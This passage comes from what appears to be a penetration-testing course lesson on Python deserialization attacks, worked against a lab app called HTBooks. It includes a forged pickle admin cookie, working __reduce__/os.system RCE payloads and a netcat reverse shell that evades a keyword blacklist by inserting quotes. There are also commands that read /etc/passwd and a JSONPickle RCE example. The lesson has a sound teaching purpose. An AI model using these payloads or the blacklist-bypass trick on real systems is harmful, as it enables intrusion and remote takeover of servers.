+<p>If we take the value and decode it locally, we can see that it starts with the bytes <code>80 04 95</code> and ends with a <code>period</code>. If you recall from the <code>Introduction to Deserialization Attacks</code> section, this very likely means it is a <code>serialized</code> Python object, and specifically that it was serialized with <code>Pickle</code> (protocol version 4).</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo gASVSgAAAAAAAACMCXV0aWwuYXV0aJSMB1Nlc3Npb26Uk5QpgZR9lCiMCHVzZXJuYW1llIwNZnJhbnoubXVlbGxlcpSMBHJvbGWUjAR1c2VylHViLg== | base64 -d | xxd
+
+00000000: 8004 954a 0000 0000 0000 008c 0975 7469  ...J.........uti
+00000010: 6c2e 6175 7468 948c 0753 6573 7369 6f6e  l.auth...Session
+00000020: 9493 9429 8194 7d94 288c 0875 7365 726e  ...)..}.(..usern
+00000030: 616d 6594 8c0d 6672 616e 7a2e 6d75 656c  ame...franz.muel
+00000040: 6c65 7294 8c04 726f 6c65 948c 0475 7365  ler...role...use
+00000050: 7294 7562 2e                             r.ub.
+</code></pre></div><p>Since this is a white-box pentest, we should check the source code to see exactly what this cookie is. By <code>grepping</code> for the cookie name, we can see that it is defined in <code>util/config.py</code>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep 'auth_8bH3mjF6n9' -rn .
+./util/config.py:5:AUTH_COOKIE_NAME = "auth_8bH3mjF6n9"
+</code></pre></div><p>And with a follow-up <code>grep</code>, we can see that the cookie is set in <code>app.py</code>...</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep 'AUTH_COOKIE_NAME' -rn .
+
+./util/config.py:5:AUTH_COOKIE_NAME = "auth_8bH3mjF6n9"
+./app.py:13:    if util.config.AUTH_COOKIE_NAME in request.cookies:
+./app.py:14:        user = util.auth.cookieToSession(request.cookies.get(util.config.AUTH_COOKIE_NAME))
+./app.py:21:    if util.config.AUTH_COOKIE_NAME in request.cookies:
+./app.py:23:        user = util.auth.cookieToSession(request.cookies.get(util.config.AUTH_COOKIE_NAME))
+./app.py:30:    if util.config.AUTH_COOKIE_NAME in request.cookies:
+./app.py:31:        user = util.auth.cookieToSession(request.cookies.get(util.config.AUTH_COOKIE_NAME))
+./app.py:38:    if util.config.AUTH_COOKIE_NAME in request.cookies:
+./app.py:45:    if util.config.AUTH_COOKIE_NAME in request.cookies:
+./app.py:53:            resp.set_cookie(util.config.AUTH_COOKIE_NAME, auth)
+./app.py:61:    resp.set_cookie(util.config.AUTH_COOKIE_NAME, '', expires=0)
+</code></pre></div><p>... specifically in the <code>login()</code> function:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+<span class="hljs-meta">@app.route(<span class="hljs-params"><span class="hljs-string">"/login"</span>, methods = [<span class="hljs-string">'GET'</span>, <span class="hljs-string">'POST'</span>]</span>)</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">login</span>():
+    <span class="hljs-keyword">if</span> util.<span class="hljs-property">config</span>.<span class="hljs-property">AUTH_COOKIE_NAME</span> <span class="hljs-keyword">in</span> request.<span class="hljs-property">cookies</span>:
+        <span class="hljs-keyword">return</span> redirect(<span class="hljs-string">"/"</span>)
+
+    <span class="hljs-keyword">if</span> request.<span class="hljs-property">method</span> == <span class="hljs-string">'POST'</span>:
+        <span class="hljs-keyword">if</span> util.<span class="hljs-property">auth</span>.<span class="hljs-title function_ invoke__">checkLogin</span>(request.<span class="hljs-property">for</span>m[<span class="hljs-string">'username'</span>], request.<span class="hljs-property">for</span>m[<span class="hljs-string">'password'</span>]):
+            resp = make_response(redirect(<span class="hljs-string">"/"</span>))
+            sess = util.<span class="hljs-property">auth</span>.<span class="hljs-title function_ invoke__">Session</span>(request.<span class="hljs-property">for</span>m[<span class="hljs-string">'username'</span>])
+            auth = util.<span class="hljs-property">auth</span>.<span class="hljs-title function_ invoke__">sessionToCookie</span>(sess).<span class="hljs-title function_ invoke__">decode</span>()
+            resp.<span class="hljs-title function_ invoke__">set_cookie</span>(util.<span class="hljs-property">config</span>.<span class="hljs-property">AUTH_COOKIE_NAME</span>, auth)
+            <span class="hljs-keyword">return</span> resp
+    
+    <span class="hljs-keyword">return</span> render_template(<span class="hljs-string">"login.html"</span>)
+...
+</code></pre></div><p>In the code snippet from <code>login()</code> we saw that the value of this cookie is generated by <code>util.auth.sessionToCookie()</code>, so taking a look inside <code>util/auth.py</code> we can see exactly what <code>util.auth.Session</code> and <code>util.auth.sessionToCookie()</code> are:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">Session</span>:
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">__init__</span>(<span class="hljs-params">self, username</span>):
+        con = sqlite3.<span class="hljs-title function_ invoke__">connect</span>(config.<span class="hljs-property">DB_NAME</span>)
+        cur = con.<span class="hljs-title function_ invoke__">cursor</span>()
+        res = cur.<span class="hljs-title function_ invoke__">execute</span>(<span class="hljs-string">"SELECT username, role FROM users WHERE username = ?"</span>, (username,))
+        <span class="hljs-variable language_">self</span>.<span class="hljs-property">username</span>, <span class="hljs-variable language_">self</span>.<span class="hljs-property">role</span> = res.<span class="hljs-title function_ invoke__">fetchone</span>()
+        con.<span class="hljs-title function_ invoke__">close</span>()
+
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">getUsername</span>(<span class="hljs-params">self</span>):
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.<span class="hljs-property">username</span>
+
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">getRole</span>(<span class="hljs-params">self</span>):
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.<span class="hljs-property">role</span>
+
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">isAdmin</span>(<span class="hljs-params">self</span>):
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.<span class="hljs-property">role</span> == <span class="hljs-string">'admin'</span>
+
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">sessionToCookie</span>(<span class="hljs-params">session</span>):
+    p = pickle.<span class="hljs-title function_ invoke__">dumps</span>(session)
+    b = base64.<span class="hljs-title function_ invoke__">b64encode</span>(p)
+    <span class="hljs-keyword">return</span> b
+
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">cookieToSession</span>(<span class="hljs-params">cookie</span>):
+    b = base64.<span class="hljs-title function_ invoke__">b64decode</span>(cookie)
+    <span class="hljs-keyword">for</span> badword <span class="hljs-keyword">in</span> [<span class="hljs-string">b"nc"</span>, <span class="hljs-string">b"ncat"</span>, <span class="hljs-string">b"/bash"</span>, <span class="hljs-string">b"/sh"</span>, <span class="hljs-string">b"subprocess"</span>, <span class="hljs-string">b"Popen"</span>]:
+        <span class="hljs-keyword">if</span> badword <span class="hljs-keyword">in</span> b:
+            <span class="hljs-keyword">return</span> <span class="hljs-literal">None</span>
+    p = pickle.<span class="hljs-title function_ invoke__">loads</span>(b)
+    <span class="hljs-keyword">return</span> p
+...
+</code></pre></div><p>Reading through the source code, we can confirm that this authentication cookie is a serialized (pickled) object.</p>
+<p>We can see in <code>app.py</code> that the <code>cookieToSession</code> is called when the user tries to access any page with the <code>auth_8bH3mjF6n9</code> cookie set. For example, <code>/admin</code>:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+<span class="hljs-meta">@app.route(<span class="hljs-params"><span class="hljs-string">"/admin"</span></span>)</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">admin</span>():
+    <span class="hljs-keyword">if</span> util.<span class="hljs-property">config</span>.<span class="hljs-property">AUTH_COOKIE_NAME</span> <span class="hljs-keyword">in</span> request.<span class="hljs-property">cookies</span>:
+        user = util.<span class="hljs-property">auth</span>.<span class="hljs-title function_ invoke__">cookieToSession</span>(request.<span class="hljs-property">cookies</span>.<span class="hljs-title function_ invoke__">get</span>(util.<span class="hljs-property">config</span>.<span class="hljs-property">AUTH_COOKIE_NAME</span>))
+        <span class="hljs-keyword">return</span> render_template(<span class="hljs-string">"admin.html"</span>, user=user)
+
+    <span class="hljs-keyword">return</span> redirect(<span class="hljs-string">"/login"</span>)
+...
+</code></pre></div></div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Object Injection (Python)<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-9-h2-1" class="anchored">Setting our Role</h2>
+<p>In the previous section, we identified a cookie that contains a serialized <code>util.auth.Session</code> object, which is deserialized each time a user tries to load a page. We saw in the definition for <code>util.auth.Session</code> that <code>isAdmin()</code> returns <code>true</code> if <code>self.role</code> is set to <code>'admin'</code>:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">isAdmin</span>(<span class="hljs-params">self</span>):
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">self</span>.<span class="hljs-property">role</span> == <span class="hljs-string">'admin'</span>
+...
+</code></pre></div><p>Since cookies are user-controlled data, our first objective is to forge an authentication cookie so that we have the <code>admin</code> role instead of the current <code>user</code> so that <code>isAdmin()</code> will return <code>true</code> and we may access the Admin Panel.</p>
+<p>For this exploit, we will need to set up the folder structure to be the same as the project:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">tree exploit/
+
+exploit/
+├── exploit-admin.py
+└── util
+    └── auth.py
+
+1 directory, 2 files
+</code></pre></div><p>In the real <code>util/auth.py</code>, the role is selected from the SQLite database, but in our <code>exploit/util/auth.py</code> we want to be able to specify the role, so we will just recreate the structure of <code>Session</code> and define our own constructor where it accepts <code>username</code> and <code>role</code> as parameters. When a class is serialized in Python, the functions defined inside don't matter, only the value of the variables, so we can delete the rest of the functions. Lastly we will copy the <code>util.auth.sessionToCookie</code> and <code>util.auth.cookieToSession</code> functions.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> pickle
+<span class="hljs-keyword">import</span> base64
+
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">Session</span>:
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">__init__</span>(<span class="hljs-params">self, username, role</span>):
+        <span class="hljs-variable language_">self</span>.<span class="hljs-property">username</span> = username
+        <span class="hljs-variable language_">self</span>.<span class="hljs-property">role</span> = role
+
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">sessionToCookie</span>(<span class="hljs-params">session</span>):
+    p = pickle.<span class="hljs-title function_ invoke__">dumps</span>(session)
+    b = base64.<span class="hljs-title function_ invoke__">b64encode</span>(p)
+    <span class="hljs-keyword">return</span> b
+
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">cookieToSession</span>(<span class="hljs-params">cookie</span>):
+    b = base64.<span class="hljs-title function_ invoke__">b64decode</span>(cookie)
+    <span class="hljs-keyword">for</span> badword <span class="hljs-keyword">in</span> [<span class="hljs-string">b"nc"</span>, <span class="hljs-string">b"ncat"</span>, <span class="hljs-string">b"/bash"</span>, <span class="hljs-string">b"/sh"</span>, <span class="hljs-string">b"subprocess"</span>, <span class="hljs-string">b"Popen"</span>]:
+        <span class="hljs-keyword">if</span> badword <span class="hljs-keyword">in</span> b:
+            <span class="hljs-keyword">return</span> <span class="hljs-literal">None</span>
+    p = pickle.<span class="hljs-title function_ invoke__">loads</span>(b)
+    <span class="hljs-keyword">return</span> p
+</code></pre></div><p>With our version of <code>util/auth.py</code> ready, we can work on our main exploit file (<code>exploit-admin.py</code>). We will instantiate a session with an arbitrary username and the admin role and call <code>util.auth.sessionToCookie</code> so we can get the corresponding cookie:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> util.auth
+
+s = util.<span class="hljs-property">auth</span>.<span class="hljs-title function_ invoke__">Session</span>(<span class="hljs-string">"attacker"</span>, <span class="hljs-string">"admin"</span>)
+c = util.<span class="hljs-property">auth</span>.<span class="hljs-title function_ invoke__">sessionToCookie</span>(s)
+<span class="hljs-built_in">print</span>(c.<span class="hljs-title function_ invoke__">decode</span>())
+</code></pre></div><p>If we run this exploit, we will get a base64-encoded value:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 exploit-admin.py 
+
+gASVRgAAAAAAAACMCXV...SNIP...b2xllIwFYWRtaW6UdWIu
+</code></pre></div><h4>Testing Locally</h4>
+<p>Before we run any attacks against the live target, we will test it out locally, like in the PHP sections.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3
+
+Python 3.10.7 (main, Oct  1 2022, 04:31:04) [GCC 12.2.0] on linux
+Type "help", "copyright", "credits" or "license" for more information.
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; import util.auth</span>
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; s = util.auth.cookieToSession(<span class="hljs-string">'gASVRgAAAAAAAACMCXV...SNIP...b2xllIwFYWRtaW6UdWIu'</span>)</span>
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; s.username</span> 
+'attacker'
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; s.role</span>
+'admin'
+</code></pre></div><p>We see in the output that <code>s.role</code> was set to <code>admin</code>, so this attack should work.</p>
+<h4>Running against the Target</h4>
+<p>We can now overwrite the value of the <code>auth_8bH3mjF6n9</code> cookie in our browser and try (re-)loading the admin panel to see if it worked, and we can see it has. The website deserialized the cookie we generated and now thinks we are a user named <code>attacker</code> with the <code>admin</code> role.</p>
+<p><img class="md-image" src="../../assets/media/bf/bfffb3584c019f57.webp" alt="HTBooks page with a green banner displaying 'HTB{...SNIP...}'. User logged in as attacker with options to log out. Footer includes contact information and links to AGB, Impressum, Kontakt, and DSVGO. Navigation includes Home, Catalog, and More." width="1107" height="388" loading="lazy" decoding="async" data-full="../../assets/media/bf/bfffb3584c019f57.webp" data-caption="HTBooks page with a green banner displaying 'HTB{...SNIP...}'. User logged in as attacker with options to log out. Footer includes contact information and links to AGB, Impressum, Kontakt, and DSVGO. Navigation includes Home, Catalog, and More."></p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Remote Code Execution<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-10-h2-1" class="anchored">Getting RCE</h2>
+<p>In the previous section, we generated a cookie value to give ourselves admin access to the website. As a final objective, we will try and abuse the known deserialization to get remote code execution on the web server.</p>
+<p>You may have already noticed in the <code>Identifying a Vulnerability</code> section that there is some sort of blacklist filter in the <code>util.auth.cookieToSession</code> function before the cookie is deserialized. We will need to keep this in mind as we develop our exploit:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">cookieToSession</span>(<span class="hljs-params">cookie</span>):
+    b = base64.<span class="hljs-title function_ invoke__">b64decode</span>(cookie)
+    <span class="hljs-keyword">for</span> badword <span class="hljs-keyword">in</span> [<span class="hljs-string">b"nc"</span>, <span class="hljs-string">b"ncat"</span>, <span class="hljs-string">b"/bash"</span>, <span class="hljs-string">b"/sh"</span>, <span class="hljs-string">b"subprocess"</span>, <span class="hljs-string">b"popen"</span>]:
+        <span class="hljs-keyword">if</span> badword <span class="hljs-keyword">in</span> b:
+            <span class="hljs-keyword">return</span> <span class="hljs-literal">None</span>
+    p = pickle.<span class="hljs-title function_ invoke__">loads</span>(b)
+    <span class="hljs-keyword">return</span> p
+...
+</code></pre></div><p>We know that we control a value that will be passed to <code>pickle.loads()</code>. If we take a look at the <a href="https://docs.python.org/3/library/pickle.html#object.__reduce__" target="_blank" rel="noopener noreferrer">documentation</a> about (un-)pickling in Python 3, we will find a lot of information describing the process. The section which is interesting for us right now is the description for the <code>object.__reduce__()</code> function.</p>
+<p>Reading about <code>object.__reduce__()</code>, we see that it returns a tuple that contains:</p>
+<ul>
+<li>
+<p>A callable object that will be called to create the initial version of the object.</p>
+</li>
+<li>
+<p>A tuple of arguments for the callable object.</p>
+</li>
+</ul>
+<p>What this means exactly is that when a pickled object is unpickled, if the pickled object contains a definition for <code>__reduce__</code>, it will be used to restore the original object. We can abuse this by returning a callable object with parameters that result in command execution.</p>
+<p>Included in the list of words banned by <code>util.auth.cookieToSession</code> are <code>subprocess</code> and <code>Popen</code>. This would be one way to achieve command execution in Python (e.g. <code>subprocess.Popen(["ls", "-l"])</code>). There are, of course, many other ways to achieve this, so to bypass the filter, we can choose something else.</p>
+<p>In this case, we want to execute <code>os.system("ping -c 5 &lt;ATTACKER_IP&gt;")</code>, just to check if the command execution works. This means we will need to define <code>__reduce__</code> so it returns <code>os.system</code> as the callable object and <code>"ping -c 5 &lt;ATTACKER_IP&gt;"</code> as the argument. Since <code>__reduce__</code> requires a <a href="https://www.w3schools.com/python/python_tuples.asp" target="_blank" rel="noopener noreferrer">tuple</a> of arguments we will use <code>("ping -c 5 &lt;ATTACKER_IP&gt;",)</code>. We create a new file named <code>exploit-rce.py</code> with the following contents:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> pickle
+<span class="hljs-keyword">import</span> base64
+<span class="hljs-keyword">import</span> os
+
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">RCE</span>:
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">__reduce__</span>(<span class="hljs-params">self</span>):
+        <span class="hljs-keyword">return</span> os.<span class="hljs-property">system</span>, (<span class="hljs-string">"ping -c 5 &lt;ATTACKER_IP&gt;"</span>,)
+
+r = RCE()
+p = pickle.<span class="hljs-title function_ invoke__">dumps</span>(r)
+b = base64.<span class="hljs-title function_ invoke__">b64encode</span>(p)
+<span class="hljs-built_in">print</span>(b.<span class="hljs-title function_ invoke__">decode</span>())
+</code></pre></div><p>Running this file, we will get a base64-encoded value that we should be able to set the authentication cookie to and achieve RCE.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 exploit-rce.py 
+
+gASVLwAAAAAAAACMBXBvc2l4lIwGc3lzdGVt...SNIP...SFlFKULg==
+</code></pre></div><h4>Testing Locally</h4>
+<p>If we test the payload locally...</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3
+
+Python 3.10.7 (main, Oct  1 2022, 04:31:04) [GCC 12.2.0] on linux
+Type "help", "copyright", "credits" or "license" for more information.
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; import util.auth</span>
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; s = util.auth.cookieToSession(<span class="hljs-string">'gASVLgAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjBNwaW5nIC1jIDUgMTI3LjAuMC4xlIWUUpQu'</span>)</span>
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.044 ms
+64 bytes from 127.0.0.1: icmp_seq=2 ttl=64 time=0.042 ms
+64 bytes from 127.0.0.1: icmp_seq=3 ttl=64 time=0.041 ms
+64 bytes from 127.0.0.1: icmp_seq=4 ttl=64 time=0.041 ms
+64 bytes from 127.0.0.1: icmp_seq=5 ttl=64 time=0.041 ms
+
+--- 127.0.0.1 ping statistics ---
+5 packets transmitted, 5 received, 0% packet loss, time 4076ms
+rtt min/avg/max/mdev = 0.041/0.041/0.044/0.001 ms
+</code></pre></div><p>...and run <code>tcpdump</code> to capture the ICMP packets so we can confirm the RCE:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo tcpdump -i lo
+
+tcpdump: verbose output suppressed, use -v[v]... for full protocol decode
+listening on lo, link-type EN10MB (Ethernet), snapshot length 262144 bytes
+15:28:15.131656 IP view-localhost &gt; view-localhost: ICMP echo request, id 63693, seq 1, length 64
+15:28:15.131668 IP view-localhost &gt; view-localhost: ICMP echo reply, id 63693, seq 1, length 64
+15:28:16.135472 IP view-localhost &gt; view-localhost: ICMP echo request, id 63693, seq 2, length 64
+...
+</code></pre></div><h4>Running against the Target</h4>
+<p>With the RCE confirmed, let's go for a reverse shell. For this we will want to run <code>nc -nv &lt;ATTACKER_IP&gt; 9999 -e /bin/sh</code> on the machine, but the words <code>nc</code> and <code>/sh</code> are blacklisted. There are many ways we can get around this, one of which is a very simple <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Command%20Injection/README.md#bypass-blacklisted-words" target="_blank" rel="noopener noreferrer">trick</a>: we can insert single quotes into the blacklisted words. The filter will not detect them anymore, and the shell will ignore them when executing the command. For example:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">h'e'ad /e't'c/p'a's's'wd
+
+root:x:0:0:root:/root:/usr/bin/zsh
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+</code></pre></div><p>With this in mind, we can update <code>exploit-rce.py</code> to contain our payload, which should bypass the blacklist filter and give us a reverse shell.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">...
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">RCE</span>:
+    <span class="hljs-keyword">def</span> <span class="hljs-title function_">__reduce__</span>(<span class="hljs-params">self</span>):
+        <span class="hljs-keyword">return</span> os.<span class="hljs-property">system</span>, (<span class="hljs-string">"n''c -nv 172.17.0.1 9999 -e /bin/s''h"</span>,)
+...
+</code></pre></div><p>Running the file gives us the base64-encoded value:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 exploit-rce.py 
+
+gASVLwAAAAAAAACMBXBvc2l4lIwGc3lzdGVt...SNIP...SFlFKULg==
+</code></pre></div><p>We can start a Netcat listener locally, and then paste the value from above into cookie value and reload the page to receive a reverse shell:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 9999
+
+Ncat: Version 7.92 ( https://nmap.org/ncat )
+Ncat: Listening on :::9999
+Ncat: Listening on 0.0.0.0:9999
+Ncat: Connection from 172.17.0.2.
+Ncat: Connection from 172.17.0.2:32823.
+ls -l
+total 56
+-rw-r--r--    1 root     root           184 Oct 11 12:55 Dockerfile
+drwxr-xr-x    1 root     root          4096 Oct 11 13:10 __pycache__
+-rw-r--r--    1 root     root          2038 Oct 11 12:57 app.py
+-rw-r--r--    1 root     root            37 Oct 10 16:51 flag.txt
+-rw-r--r--    1 root     root         20480 Oct 11 13:10 htbooks.sqlite3
+-rw-r--r--    1 root     root            27 Oct 11 12:59 requirements.txt
+drwxr-xr-x    4 root     root          4096 Oct 10 16:51 static
+drwxr-xr-x    2 root     root          4096 Oct 10 16:51 templates
+drwxr-xr-x    1 root     root          4096 Oct 10 16:51 util
+</code></pre></div><p>Note that using this cookie value with result in an <code>Internal Server Error</code> since we are not passing a legitimate <code>util.auth.Session</code> object to <code>util.auth.cookieToSession</code>, but the command still ran, so it is alright in our case.</p>
+<p><img class="md-image" src="../../assets/media/c7/c78fc6c62207eaaa.webp" alt="Internal Server Error message indicating the server encountered an error and couldn't complete the request. Possible server overload or application error." width="1107" height="216" loading="lazy" decoding="async" data-full="../../assets/media/c7/c78fc6c62207eaaa.webp" data-caption="Internal Server Error message indicating the server encountered an error and couldn't complete the request. Possible server overload or application error."></p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Tools of the Trade (Python Deserialization)<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-11-h2-1" class="anchored">Current State</h2>
+<p>There are no tools for Python deserialization attacks as popular as <a href="https://github.com/ambionics/phpggc" target="_blank" rel="noopener noreferrer">PHPGGC</a> for PHP. However, the attack vectors are relatively simple and very well-documented.</p>
+<p>As I mentioned in a previous section, <code>pickle</code> is the default serialization library that comes with Python. However, multiple other libraries offer serialization. These libraries include <a href="https://jsonpickle.github.io/" target="_blank" rel="noopener noreferrer">JSONPickle</a> and <a href="https://pyyaml.org/" target="_blank" rel="noopener noreferrer">PyYAML</a>.</p>
+<hr>
+<h2 id="section-11-h2-2" class="anchored">JSONPickle</h2>
+<p>The technique for deserialization attacks in <code>JSONPickle</code> is essentially the same as for <code>Pickle</code>. In both cases, you will create a payload using the <code>object.__reduce__()</code> function. The resulting serialized object will just look a little different.</p>
+<p>An example script of generating an RCE payload and the "vulnerable code" deserializing the payload can be seen below:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> jsonpickle
+<span class="hljs-keyword">import</span> os
+
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">RCE</span>():
+  <span class="hljs-keyword">def</span> <span class="hljs-title function_">__reduce__</span>(<span class="hljs-params">self</span>):
+    <span class="hljs-keyword">return</span> os.<span class="hljs-property">system</span>, (<span class="hljs-string">"head /etc/passwd"</span>,)
+
+<span class="hljs-comment"># Serialize (generate payload)</span>
+exploit = jsonpickle.<span class="hljs-title function_ invoke__">encode</span>(RCE())
+<span class="hljs-built_in">print</span>(exploit)
+
+<span class="hljs-comment"># Deserialize (vulnerable code)</span>
+jsonpickle.<span class="hljs-title function_ invoke__">decode</span>(exploit)
+</code></pre></div><p>Running the example script results in proof of code execution:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 jsonpickle-example.py 
+
+{"py/reduce": [{"py/function": "posix.system"}, {"py/tuple": ["head /etc/passwd"]}]}
+root:x:0:0:root:/root:/usr/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+</code></pre></div><p>Some good content covering attacks for <code>JSONPickle</code> and <code>Pickle</code> are:</p>
+<ul>
+<li><a href="https://davidhamann.de/2020/04/05/exploiting-python-pickle/" target="_blank" rel="noopener noreferrer">https://davidhamann.de/2020/04/05/exploiting-python-pickle/</a></li>
+<li><a href="https://versprite.com/blog/application-security/into-the-jar-jsonpickle-exploitation/" target="_blank" rel="noopener noreferrer">https://versprite.com/blog/application-security/into-the-jar-jsonpickle-exploitation/</a></li>
+</ul>
+<hr>
+<h2 id="section-11-h2-3" class="anchored">YAML (PyYAML, ruamel.yaml)</h2>
+<p>These libraries serialize data into <a href="https://yaml.org/" target="_blank" rel="noopener noreferrer">YAML</a> format. Once again, we can serialize an object with a <code>__reduce__</code> function to get command execution. The serialized data will be in YAML format this time. <a href="https://pypi.org/project/ruamel.yaml/" target="_blank" rel="noopener noreferrer">Ruamel.yaml</a> is based on <a href="https://pyyaml.org/" target="_blank" rel="noopener noreferrer">PyYAML</a>, so the same attack technique works for both:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> yaml
